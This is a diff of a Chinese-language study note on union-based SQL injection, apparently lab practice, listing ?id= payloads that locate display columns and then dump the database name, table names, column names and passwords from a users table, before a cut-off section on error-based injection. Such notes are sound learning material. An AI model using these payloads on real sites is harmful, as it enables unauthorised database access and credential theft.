@@ -27,15 +27,19 @@ tags: ["notes"]
 ```
 为得到回显位，不能让原本的输出结果输出出来
 输入?id=-1
+使用`union`进行联合查询
 ```
 ?id=-1' union select 1,2,3 --+   页面出现 2 和 3，确定回显位
 ```
 2. 查库查表查列查数据
 我已启动
-使用union 进行联合查询
+使用union进行联合查询
 ```
 ?id=-1' union select 1,2,database() --+  得到库名
 ?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database() --+  得到表名
 ?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_name='刚刚查到的表名' --+  得到列名
-?id=-1' union select 1,2,group_concat(concat_ws(':',username,password)) from users --+
+?id=-1' union select 1,2,password from users where id=1 --+  得到要查的东西
 ```
+#### 2.报错注入
+联合查询注入的简单升级版，适用于查询结果不回显的情况
+只需将`union`
